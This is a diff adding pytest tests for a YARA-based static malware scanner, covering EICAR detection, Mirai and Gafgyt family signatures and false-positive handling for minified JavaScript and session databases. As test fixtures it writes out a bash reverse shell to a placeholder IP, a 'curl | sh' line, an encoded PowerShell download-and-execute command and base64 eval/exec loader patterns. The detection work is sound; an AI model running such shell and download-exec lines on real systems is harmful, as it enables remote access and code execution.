@@ -3,6 +3,7 @@ import base64
 import os
 import queue
 import time
+from pathlib import Path
 
 import pytest
 
@@ -26,6 +27,68 @@ def test_eicar(tmp_path, scanner):
     f = tmp_path / "eicar.txt"
     f.write_text(r"X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*")
     assert "yara.EICAR_Test_File" in rules_of(scanner.scan_file(f))
+
+
+def test_yara_family_e_auto_contain_vao_para_a_evidencia(tmp_path, scanner):
+    regras = tmp_path / "regras"
+    regras.mkdir()
+    (regras / "fam.yar").write_text(
+        'rule Fam_Teste { meta: severity = "CRITICAL" family = "Teste" auto_contain = true '
+        'strings: $a = "MARCADOR-FAMILIA-TESTE" condition: $a }')
+    f = tmp_path / "amostra.bin"
+    f.write_text("MARCADOR-FAMILIA-TESTE")
+    a = next(a for a in StaticScanner(extra_rule_dirs=[str(regras)]).scan_file(f) if a.rule == "yara.Fam_Teste")
+    assert a.evidence["family"] == "Teste" and a.evidence["auto_contain"] is True
+    # regra de técnica (sem family) continua sem esses campos
+    e = tmp_path / "eicar.txt"
+    e.write_text(r"X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*")
+    assert all("family" not in x.evidence for x in scanner.scan_file(e))
+
+
+_ELF = b"\x7fELF\x02\x01\x01" + b"\x00" * 57
+# só os textos que as regras procuram, num cabeçalho ELF vazio: nada executável
+_MIRAI = [b"ZA\x11\x17\x13\x13\x00", b"TKXZT\x00", b"FGDCWNV\x00", b"ZOJFKRA\x00", b"QWRRMPV\x00", b"CFOKL\x00"]
+_GAFGYT = [b" LOLNOGTFO\x00", b" KILLATTK\x00", b" GETLOCALIP\x00"]
+
+
+@pytest.mark.parametrize("regra,familia,trechos,minimo", [
+    ("yara.Mirai_Tabela_Credenciais", "Mirai", _MIRAI, 4),
+    ("yara.Gafgyt_Comandos_CnC", "Gafgyt", _GAFGYT, 2),
+])
+def test_regras_de_familia(scanner, regra, familia, trechos, minimo):
+    def hits(data):
+        return [a for a in scanner.scan_bytes(Path("x"), data) if a.rule == regra]
+
+    (a,) = hits(_ELF + b"".join(trechos[:minimo]))
+    assert a.severity == Severity.CRITICAL and a.evidence["family"] == familia and a.evidence["auto_contain"] is True
+    assert hits(_ELF + b"".join(trechos[:minimo - 1])) == []     # um trecho a menos não basta
+    assert hits(b"#!/bin/sh\n" + b"".join(trechos)) == []         # fora de um ELF nunca
+
+
+def _elfs_do_sistema():
+    pastas = [Path("/usr/bin").iterdir(), Path("/usr/sbin").iterdir(), Path("/usr/lib/x86_64-linux-gnu").rglob("*")]
+    for p in (p for pasta in pastas for p in pasta):
+        try:
+            if p.is_file() and not p.is_symlink() and p.stat().st_size < 8 * 1024 * 1024:
+                with p.open("rb") as fh:
+                    if fh.read(4) == b"\x7fELF":
+                        yield p
+        except OSError:
+            continue
+
+
+@pytest.mark.skipif(not Path("/usr/lib/x86_64-linux-gnu").is_dir(), reason="só Linux x86-64")
+def test_regras_de_familia_nao_acertam_binarios_do_sistema(scanner):
+    # regra de família contém sozinha: nenhum programa ou biblioteca legítima pode bater
+    vistos, acertos = 0, []
+    for p in _elfs_do_sistema():
+        vistos += 1
+        try:
+            acertos += [f"{p}: {m.rule}" for m in scanner.rules.match(str(p)) if (m.meta or {}).get("family")]
+        except Exception:  # noqa: BLE001 - arquivo sumiu ou sem permissão: só pula
+            continue
+    assert acertos == []
+    assert vistos > 500        # não passa vazio
 
 
 def test_python_exec_of_decoded_payload(tmp_path, scanner):
@@ -423,3 +486,110 @@ def test_regra_de_familia_nao_e_rebaixada_em_texto(tmp_path):
     got = [a for a in StaticScanner(extra_rule_dirs=[str(regras)]).scan_file(f)
            if a.rule == "yara.Familia_X"]
     assert got and got[0].severity == Severity.CRITICAL
+
+
+
+# ------------------------------------------- falsos positivos: EICAR citado, .db, front matter, JS minificado
+PS_CODIFICADO = "powershell.exe -NoP -enc " + "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBi" + "\n"
+PS_DOWNLOAD = "IEX (New-Object Net.WebClient).DownloadString('http://x/a.ps1')\n"
+
+
+def test_eicar_citado_em_codigo_de_teste_nao_dispara(tmp_path, scanner):
+    # backup sem extensao (ex.: file-history do Claude Code) de um teste que escreve o EICAR
+    f = tmp_path / "e4b3b28952333305@v1"
+    f.write_text(f"def test_eicar(tmp_path):\n    (tmp_path / 'e.com').write_text(r'{EICAR}')\n" + "# x\n" * 300)
+    assert "yara.EICAR_Test_File" not in rules_of(scanner.scan_file(f))
+
+
+@pytest.mark.parametrize("nome, conteudo", [
+    ("eicar.com", EICAR.encode()),
+    ("eicar_nl.txt", EICAR.encode() + b"\r\n"),
+    ("sem_extensao", b"\xef\xbb\xbf" + EICAR.encode()),   # com BOM UTF-8
+])
+def test_eicar_solto_continua_detectado(tmp_path, scanner, nome, conteudo):
+    # em memoria: o antivirus do Windows apaga um EICAR gravado em disco
+    assert "yara.EICAR_Test_File" in rules_of(scanner.scan_bytes(tmp_path / nome, conteudo))
+
+
+@pytest.mark.parametrize("ext", [".db", ".sqlite"])
+def test_banco_de_sessao_com_powershell_nao_passa_de_medium(tmp_path, scanner, ext):
+    f = tmp_path / f"sessao{ext}"
+    f.write_bytes(b"SQLite format 3\x00" + (PS_CODIFICADO + PS_DOWNLOAD).encode())
+    alerts = [a for a in scanner.scan_file(f) if a.rule == "yara.PS_Encoded_Or_Download_Exec"]
+    assert alerts and max(a.severity for a in alerts) <= Severity.MEDIUM
+
+
+def test_powershell_codificado_em_script_continua_high(tmp_path, scanner):
+    f = tmp_path / "run.ps1"
+    f.write_text(PS_CODIFICADO + PS_DOWNLOAD)
+    got = [a for a in scanner.scan_file(f) if a.rule == "yara.PS_Encoded_Or_Download_Exec"]
+    assert got and got[0].severity == Severity.HIGH
+
+
+def test_definicao_de_agente_de_seguranca_nao_passa_de_medium(tmp_path, scanner):
+    # container-breakout.md / payload-crafter.md: front matter de agente + exemplos de ataque
+    f = tmp_path / "container-breakout.md"
+    f.write_text(
+        "---\nname: container-breakout\ndescription: Agente de pentest para escape de containers\n"
+        "tools: Bash, Read, Write\n---\n# Container breakout\n\n```bash\n"
+        "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\ncurl http://x/a.sh | sh\n```\n\n```powershell\n"
+        + PS_CODIFICADO + PS_DOWNLOAD + "```\n")
+    alerts = scanner.scan_file(f)
+    assert {"yara.Reverse_Shell_Patterns", "yara.PS_Encoded_Or_Download_Exec"} <= rules_of(alerts)
+    assert max(a.severity for a in alerts) <= Severity.MEDIUM
+
+
+def _js_minificado(extra=""):
+    # uma linha enorme, `function(` em abundancia e `fromCharCode`, como em bundles de extensao
+    corpo = "var a=function(b){return String.fromCharCode(b)};" * 60
+    return f"(function(){{{corpo}{extra}}})();\n"
+
+
+def test_js_minificado_com_imagem_embutida_nao_e_ofuscado(tmp_path, scanner):
+    img = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "content-script-combo.js"
+    f.write_text(_js_minificado(f"var css=\"background:url(data:image/png;base64,{img})\";eval('1');"))
+    assert "heur.obfuscated_script" not in rules_of(scanner.scan_file(f))
+
+
+def test_function_minusculo_nao_e_execucao_dinamica(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "bundle.js"
+    f.write_text(_js_minificado(f"var d=\"{blob}\";"))
+    assert "heur.obfuscated_script" not in rules_of(scanner.scan_file(f))
+
+
+def test_regexp_exec_e_execcommand_nao_sao_execucao_dinamica(tmp_path, scanner):
+    # bundle de editor: tabela longa de letras/numeros, `re.exec(s)` e `document.execCommand`
+    tabela = "".join(f"tld{i}abc" for i in range(300))
+    f = tmp_path / "EditorImpl.js"
+    f.write_text(_js_minificado(f"var t=\"{tabela}\";var m=/x/.exec(s);document.execCommand('copy');"))
+    assert "heur.obfuscated_script" not in rules_of(scanner.scan_file(f))
+
+
+def test_exec_de_python_continua_contando(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "loader.py"
+    f.write_text(f"import base64\nd='{blob}'\nx=base64.b64decode(d)\nexec(x)\n")
+    assert "heur.obfuscated_script" in rules_of(scanner.scan_file(f))
+
+
+def test_js_ofuscado_de_verdade_continua_detectado(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "loader.js"
+    f.write_text(_js_minificado(f"var d=\"{blob}\";eval(atob(d));"))
+    assert "heur.obfuscated_script" in rules_of(scanner.scan_file(f))
+
+
+def test_js_com_payload_em_data_uri_de_script_continua_detectado(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "loader2.js"
+    f.write_text(_js_minificado(f"var d=\"data:text/javascript;base64,{blob}\";eval(atob(d.split(',')[1]));"))
+    assert "heur.obfuscated_script" in rules_of(scanner.scan_file(f))
+
+
+def test_new_function_com_f_maiuscula_ainda_conta_como_execucao(tmp_path, scanner):
+    blob = base64.b64encode(os.urandom(900)).decode()
+    f = tmp_path / "loader3.js"
+    f.write_text(f"var d=\"{blob}\";var x=atob(d);new Function(x)();\n")
+    assert "heur.obfuscated_script" in rules_of(scanner.scan_file(f))
